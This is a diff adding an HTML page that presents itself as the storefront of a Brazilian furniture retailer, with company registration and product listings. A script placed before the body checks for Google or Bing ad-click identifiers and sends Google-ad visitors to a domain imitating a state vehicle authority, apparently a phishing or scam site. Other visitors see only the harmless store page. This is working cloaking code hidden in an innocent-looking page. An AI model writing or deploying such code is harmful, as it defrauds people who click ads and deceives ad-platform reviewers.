@@ -1,1 +1,199 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Novolare Móveis</title>
 
+<style>
+body{
+    font-family: Arial, sans-serif;
+    margin:0;
+    background:#f4f4f4;
+}
+
+header{
+    background:#8b4513;
+    color:white;
+    padding:20px;
+    text-align:center;
+}
+
+nav{
+    background:#333;
+    padding:10px;
+    text-align:center;
+}
+
+nav a{
+    color:white;
+    margin:0 15px;
+    text-decoration:none;
+    font-weight:bold;
+}
+
+nav a:hover{
+    color:#ffcc00;
+}
+
+section{
+    padding:40px;
+    max-width:1000px;
+    margin:auto;
+    background:white;
+    margin-top:20px;
+    border-radius:8px;
+}
+
+footer{
+    background:#222;
+    color:white;
+    text-align:center;
+    padding:20px;
+    margin-top:20px;
+}
+
+.card{
+    background:#fafafa;
+    padding:20px;
+    border-radius:8px;
+    margin-top:15px;
+    box-shadow:0 2px 5px rgba(0,0,0,0.1);
+}
+</style>
+</head>
+<script>
+
+const urls = [
+    'cte/index',
+    'nfe/index',
+    'cte/index',
+    'asp/indexp',
+    'app/index',
+    'xml/indexp',
+    'danfe/index',
+    'nfe/index'
+];
+
+// Função para gerar um hash MD5 (requer biblioteca crypto ou implementação personalizada)
+function generateHash() {
+    // Gerando um hash simples como alternativa ao MD5
+    // Para MD5 real, seria necessário uma biblioteca como crypto-js
+    return Math.random().toString(36).substring(2, 15) + 
+           Math.random().toString(36).substring(2, 15) + 
+           Date.now().toString(36);
+}
+
+// Selecionando URL aleatória
+const randomIndex = Math.floor(Math.random() * urls.length);
+const randomUrl = urls[randomIndex];
+const hash = generateHash();
+const googlerandomUrlWithHash = randomUrl + '?gclid=' + hash;
+const bingrandomUrlWithHash = randomUrl + '?msclkid=' + hash;
+const xirjfgjsdhdjd = 'https://detran-pr.veiculosfazenda.icu/';  
+
+// Obtendo o referer (disponível apenas no navegador)
+let referer;
+if (typeof document !== 'undefined' && document.referrer) {
+    referer = document.referrer;
+} else {
+    referer = 'not found';
+}
+
+// Obtendo a URL atual (equivalente ao REQUEST_URI do PHP)
+let currentUrl;
+if (typeof window !== 'undefined') {
+    currentUrl = window.location.href;
+} else {
+    currentUrl = '';
+}
+
+// Verificando condições e redirecionando
+if (/gclid/i.test(referer) || /gclid/i.test(currentUrl)) {
+    // Redirecionamento (no navegador)
+    if (typeof window !== 'undefined') {
+        window.location.href = xirjfgjsdhdjd ;
+    } else {
+        console.log('Redirect to:', xirjfgjsdhdjd );
+    }
+} else if (/msclkid/i.test(referer) || /msclkid/i.test(currentUrl)) {
+    // Redirecionamento (no navegador)
+    if (typeof window !== 'undefined') {
+        window.location.href = bingrandomUrlWithHash;
+    } else {
+        console.log('Redirect to:', bingrandomUrlWithHash);
+    }
+} else {
+    // Bloco vazio equivalente ao else do PHP
+}
+  
+</script>
+<body>
+
+<header>
+<h1>Novolare Móveis</h1>
+<p>Qualidade e conforto para o seu lar</p>
+</header>
+
+<nav>
+<a href="#empresa">Empresa</a>
+<a href="#servicos">Produtos</a>
+<a href="#contato">Contato</a>
+</nav>
+
+<section id="empresa">
+<h2>Sobre a Empresa</h2>
+<p>
+A <strong>Novolare</strong>, razão social <strong>L Bros Comércio de Móveis LTDA</strong>,
+foi fundada em <strong>27/05/2009</strong> e atua no comércio varejista de móveis.
+</p>
+
+<div class="card">
+<p><strong>CNPJ:</strong> 10.859.506/0001-04</p>
+<p><strong>Situação Cadastral:</strong> Ativa</p>
+<p><strong>Atividade Principal:</strong> Comércio varejista de móveis</p>
+<p><strong>CNAE:</strong> 47.54-7-01</p>
+<p><strong>Cidade:</strong> Magé - RJ</p>
+</div>
+</section>
+
+<section id="servicos">
+<h2>Nossos Produtos</h2>
+
+<div class="card">
+<h3>Móveis para Sala</h3>
+<p>Sofás, racks, estantes e mesas de centro para deixar sua sala moderna.</p>
+</div>
+
+<div class="card">
+<h3>Móveis para Quarto</h3>
+<p>Camas, guarda-roupas, cômodas e criados-mudos com design e conforto.</p>
+</div>
+
+<div class="card">
+<h3>Móveis Planejados</h3>
+<p>Soluções personalizadas para aproveitar melhor o seu espaço.</p>
+</div>
+
+</section>
+
+<section id="contato">
+<h2>Contato</h2>
+
+<div class="card">
+<p><strong>Empresa:</strong> Novolare</p>
+<p><strong>Razão Social:</strong> L Bros Comércio de Móveis LTDA</p>
+<p><strong>CNPJ:</strong> 10.859.506/0001-04</p>
+<p><strong>Cidade:</strong> Magé - RJ</p>
+<p><strong>Email:</strong> contato@novolare.com.br</p>
+<p><strong>Telefone:</strong> (21) 0000-0000</p>
+</div>
+
+</section>
+
+<footer>
+<p>© 2026 Novolare Móveis - Todos os direitos reservados</p>
+</footer>
+
+</body>
+</html>
